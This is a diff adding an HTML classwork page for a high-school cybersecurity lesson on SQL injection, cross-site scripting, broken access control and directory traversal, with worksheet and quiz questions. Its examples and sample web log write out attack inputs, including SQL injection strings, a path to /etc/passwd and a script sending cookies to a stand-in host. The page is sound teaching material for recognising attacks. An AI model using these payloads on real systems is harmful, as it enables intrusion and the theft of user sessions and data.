@@ -1,0 +1,102 @@
+<!doctype html>
+<html lang="en"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>AP Cybersecurity Lesson 5.1 Classwork · Application and Data Attacks</title>
+<meta name="robots" content="noindex">
+<link rel="icon" href="../../../../favicon.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,600;12..96,800&family=Atkinson+Hyperlegible:wght@400;700&family=JetBrains+Mono:wght@400;600&display=swap">
+<link rel="stylesheet" href="../../resources.css">
+<link rel="stylesheet" href="../../classwork.css">
+<style>
+.mail{background:#fff;color:#1b2430;border:1.5px solid #9aa8b8;border-radius:10px;padding:10px 14px;line-height:1.5;text-align:left;margin:6px 0 10px}
+.mail .h{font:12.5px var(--f-mono,monospace);color:#33475b;border-bottom:1px solid #d5dde6;padding-bottom:6px;margin-bottom:6px}
+.mail .att{margin-top:6px;font-size:13px}
+.logbox{background:#0B1620;color:#D7E7EF;border-radius:10px;padding:10px 12px;font:13px var(--f-mono,monospace);white-space:pre-wrap;margin:6px 0 10px}
+.mc ol{margin:4px 0 8px 0;padding-left:26px}.mc ol li{margin:2px 0}
+</style>
+<script async src="/analytics.js?v=1"></script>
+</head>
+<body style="--lv:#0F7B78;--lv-ink:#FFFFFF;--lv-soft:#DDF1EF">
+<div class="toolbar">
+  <a class="btn" href="../">← AP Cybersecurity resources</a><span class="label">Classroom Edition · Lesson 5.1</span><span class="spacer"></span>
+  <a class="btn" href="lesson-plan.html">Lesson plan</a><a class="btn" href="slides.html">Slides</a>
+  <button class="btn" id="pStudents">Print student pages</button><button class="btn primary" id="pAll">Print with answer key</button>
+</div>
+
+<section class="page">
+  <div class="head">
+    <div><span class="label">AP Cybersecurity · Lesson 5.1 classwork</span><h1>Application and Data Attacks</h1></div>
+    <div class="name">Name<div></div>Date<div></div></div>
+  </div>
+  <div class="key-ref"><span><b>Words:</b> input</span><span>SQL injection</span><span>database</span><span>cross-site scripting (XSS)</span><span>access control</span><span>data breach</span><span>directory traversal</span></div>
+  <h2>Part A · Name that attack <span class="pts">Detect attacks</span></h2>
+  <p class="instr">Write the attack name and the part of the CIA triad it mainly harms.</p>
+  <table class="pat">
+    <thead><tr><th style="width:4%">#</th><th style="width:52%">What happened</th><th>Attack</th><th>C, I or A?</th></tr></thead>
+    <tbody><tr><td>1</td><td>A login username of &#39; OR 1=1 -- logs the attacker in</td><td class="blank"></td><td class="blank"></td></tr>
+      <tr><td>2</td><td>A forum comment with a script steals readers&#39; cookies</td><td class="blank"></td><td class="blank"></td></tr>
+      <tr><td>3</td><td>Changing id=88 to id=89 shows another patient&#39;s record</td><td class="blank"></td><td class="blank"></td></tr>
+      <tr><td>4</td><td>A search box input of &#39;; DROP TABLE orders; -- deletes data</td><td class="blank"></td><td class="blank"></td></tr>
+      <tr><td>5</td><td>A file request for ../../config/passwords.txt works</td><td class="blank"></td><td class="blank"></td></tr></tbody>
+  </table>
+  <h2>Part B · Read the web log <span class="pts">Detect attacks · Analyze evidence</span></h2>
+  <pre class="logbox">TIME   USER   REQUEST
+09:01  u2040  GET /grades?student=2040
+09:02  u2040  GET /grades?student=2041
+09:02  u2040  GET /grades?student=2042
+09:10  guest  POST /login  user=admin&#39;--
+09:15  u3001  POST /comment  text=&lt;script&gt;new Image().src=&quot;//x.io/?&quot;+document.cookie&lt;/script&gt;
+09:20  u1777  GET /files?f=../../../etc/passwd</pre>
+  <div class="q"><span class="num">6</span><div class="task"><div class="lines"><p style="margin:0 0 6px">Name each attack you see and the line(s) that show it.</p><div class="ln"></div><div class="ln"></div><div class="ln"></div><div class="ln"></div></div></div></div>
+</section>
+
+<section class="page">
+  <h2 style="margin-top:0">Part B · continued</h2>
+  <div class="q"><span class="num">7</span><div class="task"><div class="lines"><p style="margin:0 0 6px">Which attack could affect every student who visits the page? Why?</p><div class="ln"></div><div class="ln"></div></div></div></div>
+  <h2>Part C · What went wrong? <span class="pts">Analyze risk</span></h2>
+  <p class="instr">Write the weakness that allowed each attack.</p>
+  <div class="q"><span class="num">8</span><div class="task"><div class="lines"><p style="margin:0 0 6px">SQL injection on the login form</p><div class="ln"></div><div class="ln"></div></div></div></div>
+  <div class="q"><span class="num">9</span><div class="task"><div class="lines"><p style="margin:0 0 6px">XSS in the comments</p><div class="ln"></div><div class="ln"></div></div></div></div>
+  <div class="q"><span class="num">10</span><div class="task"><div class="lines"><p style="margin:0 0 6px">Seeing another student&#39;s grades by changing the URL</p><div class="ln"></div><div class="ln"></div></div></div></div>
+</section>
+
+<section class="page">
+  <h2 style="margin-top:0">Part D · AP-style questions <span class="pts">Circle one answer.</span></h2>
+  <div class="mc"><p><b>11.</b> Which attack runs code in other users&#39; browsers?</p><ol type="A"><li>Cross-site scripting</li><li>SQL injection</li><li>DDoS</li><li>Port scan</li></ol></div>
+  <div class="mc"><p><b>12.</b> The input &#39; OR 1=1 -- is a sign of…</p><ol type="A"><li>SQL injection</li><li>Phishing</li><li>Tailgating</li><li>Brute force</li></ol></div>
+  <div class="mc"><p><b>13.</b> Changing id=10 to id=11 in a URL and seeing someone else&#39;s data is…</p><ol type="A"><li>Broken access control</li><li>Encryption</li><li>Hashing</li><li>A firewall</li></ol></div>
+  <div class="mc"><p><b>14.</b> What is the root cause of most injection attacks?</p><ol type="A"><li>Trusting user input</li><li>Slow servers</li><li>Long passwords</li><li>Too many backups</li></ol></div>
+  <h2>Reflect</h2>
+  <p class="instr" style="margin-bottom:4px">Why should developers treat every input as possibly dangerous?</p>
+  <div class="ln"></div><div class="ln"></div><div class="ln"></div>
+</section>
+
+<section class="page">
+  <h2 style="margin-top:0">Part E · Words and pictures <span class="pts">Language practice</span></h2>
+  <p class="instr">Draw a line from each word to its meaning.</p>
+  <div class="match">
+    <ol class="mw"><li><b>input</b> <span class="es" lang="es">(entrada)</span></li><li><b>SQL injection</b> <span class="es" lang="es">(inyección SQL)</span></li><li><b>database</b> <span class="es" lang="es">(base de datos)</span></li><li><b>cross-site scripting (XSS)</b> <span class="es" lang="es">(secuencia de comandos en sitios cruzados)</span></li><li><b>access control</b> <span class="es" lang="es">(control de acceso)</span></li></ol>
+    <ol class="mm" type="a"><li>typing database commands into an input box</li><li>putting a script into a page so it runs for other users</li><li>rules about who can see or change data</li><li>data a person types or sends into an app</li><li>an organized place where an app stores data</li></ol>
+  </div>
+  <p class="instr" style="margin-top:14px">Circle the best answer.</p>
+  <div class="mc"><p><b>15.</b> ⌨️ What a user types into an app is called…</p><div class="opts"><span><b>a)</b> input</span><span><b>b)</b> output</span><span><b>c)</b> Wi-Fi</span></div></div>
+  <div class="mc"><p><b>16.</b> 🗄️ An app stores data in a…</p><div class="opts"><span><b>a)</b> database</span><span><b>b)</b> backpack</span><span><b>c)</b> cable</span></div></div>
+  <p class="instr" style="margin-top:14px">Finish each sentence. Use the word bank.</p>
+  <div class="bank"><b>Word bank:</b> <span>input</span><span>script</span><span>database</span><span>check</span></div>
+  <p class="frame"><b>17.</b> Apps should <span class="gap"></span> every input.</p>
+  <p class="frame"><b>18.</b> XSS puts a <span class="gap"></span> in a web page.</p>
+  <p class="frame"><b>19.</b> SQL injection attacks the <span class="gap"></span>.</p>
+  <p class="frame"><b>20.</b> Never trust user <span class="gap"></span>.</p>
+</section>
+
+<div id="key-slot"></div>
+
+<script src="../../resources.js"></script>
+<script src="../../key-lock.js?v=1"></script>
+<script>
+// The answer key page is encrypted (answer-key.enc.json); KeyLock opens it for approved teachers only.
+document.getElementById('pAll').onclick=e=>KeyLock.run(e.target,async()=>{ const slot=document.getElementById('key-slot'); if(slot){ slot.outerHTML=await KeyLock.html('./') } document.body.classList.remove('no-key'); setTimeout(print,500) });
+document.getElementById('pStudents').onclick=()=>{ document.body.classList.add('no-key'); print(); setTimeout(()=>document.body.classList.remove('no-key'),500) };
+</script>
+</body></html>
